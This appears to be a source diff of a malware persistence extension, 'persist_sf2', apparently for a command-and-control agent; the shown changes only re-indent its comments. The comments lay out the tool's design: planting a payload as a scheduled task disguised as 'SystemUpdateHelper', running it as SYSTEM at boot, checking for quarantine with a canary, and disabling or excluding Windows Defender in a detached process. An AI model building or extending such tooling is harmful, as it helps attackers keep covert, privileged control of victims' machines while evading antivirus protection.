@@ -4,22 +4,22 @@
 //
 // Why the scheduled task is the "sure fire" choice over Run keys,
 // services, and startup links:
-//   - needs NO elevation (HKLM Run and services do)
-//   - fires reliably at every interactive logon; with the optional
-//     "boot" trigger (elevated) it fires AT SYSTEM STARTUP as SYSTEM -
-//     no logon required at all
-//   - survives profile resets and is not dropped by any default Windows
-//     hardening (unlike Run keys under some policies)
-//   - uses the PowerShell ScheduledTasks cmdlets, so the executable path
-//     is passed as a real parameter - no schtasks.exe /tr quoting
-//     failures with paths that contain spaces
+// - needs NO elevation (HKLM Run and services do)
+// - fires reliably at every interactive logon; with the optional
+// "boot" trigger (elevated) it fires AT SYSTEM STARTUP as SYSTEM -
+// no logon required at all
+// - survives profile resets and is not dropped by any default Windows
+// hardening (unlike Run keys under some policies)
+// - uses the PowerShell ScheduledTasks cmdlets, so the executable path
+// is passed as a real parameter - no schtasks.exe /tr quoting
+// failures with paths that contain spaces
 //
 // "Sure fire" still has three preconditions, each enforced or checked
 // by this script - they are the lessons of real failures:
-//   1. the payload must not be quarantined ON WRITE   -> burn check + canary
-//   2. the payload must be allowed to RUN at trigger
-//      time (Defender RTP/behavior/cloud)              -> post-plant neuter
-//   3. the payload must exist at a STABLE path         -> stable_drop
+// 1. the payload must not be quarantined ON WRITE -> burn check + canary
+// 2. the payload must be allowed to RUN at trigger
+// time (Defender RTP/behavior/cloud) -> post-plant neuter
+// 3. the payload must exist at a STABLE path -> stable_drop
 //
 // Order is deliberate: quiet work (canary, copy, task registration)
 // first; the loud AV tamper last, in a DETACHED child process, so a flag
@@ -27,20 +27,20 @@
 // exists.
 //
 // Usage
-//   extension load persist_sf2
-//   extension load persist_sf2 <label>
-//   extension load persist_sf2 <label> <binary.exe>
-//   extension load persist_sf2 <label> <binary.exe> boot   (elevated)
+// extension load persist_sf2
+// extension load persist_sf2 <label>
+// extension load persist_sf2 <label> <binary.exe>
+// extension load persist_sf2 <label> <binary.exe> boot (elevated)
 //
 // Return JSON
-//   { "result": "success"|"already_persisted"|"error",
-//     "label", "privilege", "binary", "stable_binary",
-//     "method": "scheduled_task",
-//     "trigger": "onlogon"|"boot_system",
-//     "task_principal": "who the task runs as (SYSTEM, logon user, ...)",
-//     "av_action": "not_applicable"|"rtp_already_off"|"excluded"|
-//                  "defender_disabled"|"disabled_and_excluded"|"failed"|"unknown",
-//     "av_detail", "warnings", "cleanup_cmd", "cleanup_binary" }
+// { "result": "success"|"already_persisted"|"error",
+// "label", "privilege", "binary", "stable_binary",
+// "method": "scheduled_task",
+// "trigger": "onlogon"|"boot_system",
+// "task_principal": "who the task runs as (SYSTEM, logon user, ...)",
+// "av_action": "not_applicable"|"rtp_already_off"|"excluded"|
+// "defender_disabled"|"disabled_and_excluded"|"failed"|"unknown",
+// "av_detail", "warnings", "cleanup_cmd", "cleanup_binary" }
 
 // ── Config ────────────────────────────────────────────────────────────
 let LABEL = "SystemUpdateHelper";
@@ -239,25 +239,25 @@ print_log("[persist_sf2] stable_path=" + stable_path);
 // Principal selection matters more than the trigger, and it is the
 // usual reason registration fails from a SYSTEM (or other
 // non-interactive) session:
-//   - Register-ScheduledTask run as SYSTEM without an explicit
-//     -User/-LogonType dies with "The operator or administrator has
-//     refused the request"
-//   - an AtLogOn task whose principal is SYSTEM would NEVER FIRE,
-//     because SYSTEM does not log on interactively
+// - Register-ScheduledTask run as SYSTEM without an explicit
+// -User/-LogonType dies with "The operator or administrator has
+// refused the request"
+// - an AtLogOn task whose principal is SYSTEM would NEVER FIRE,
+// because SYSTEM does not log on interactively
 // So the principal is chosen deliberately:
-//   boot trigger            : SYSTEM, -LogonType ServiceAccount, AtStartup
-//   SYSTEM session,         : task runs as THAT user in THEIR session
-//   logon user known          (an agent expecting a desktop wants this)
-//   SYSTEM session,         : SYSTEM, -LogonType ServiceAccount, AtLogOn -
-//   no logon user known       fires on ANY interactive logon
-//   normal user session     : current user, AtLogOn
+// boot trigger: SYSTEM, -LogonType ServiceAccount, AtStartup
+// SYSTEM session,: task runs as THAT user in THEIR session
+// logon user known (an agent expecting a desktop wants this)
+// SYSTEM session,: SYSTEM, -LogonType ServiceAccount, AtLogOn -
+// no logon user known fires on ANY interactive logon
+// normal user session: current user, AtLogOn
 //
 // Three INDEPENDENT registration attempts, each error captured:
-//   A. ScheduledTasks cmdlets with the deliberate principal
-//   B. explicit task XML via Register-ScheduledTask -Xml (a different
-//      code path in the scheduler; immune to cmdlet parameter-set and
-//      account-name resolution quirks)
-//   C. schtasks.exe /create
+// A. ScheduledTasks cmdlets with the deliberate principal
+// B. explicit task XML via Register-ScheduledTask -Xml (a different
+// code path in the scheduler; immune to cmdlet parameter-set and
+// account-name resolution quirks)
+// C. schtasks.exe /create
 // If all three fail, the JSON carries every raw output PLUS the
 // scheduler service state - no more blind "cannot find" errors.
 
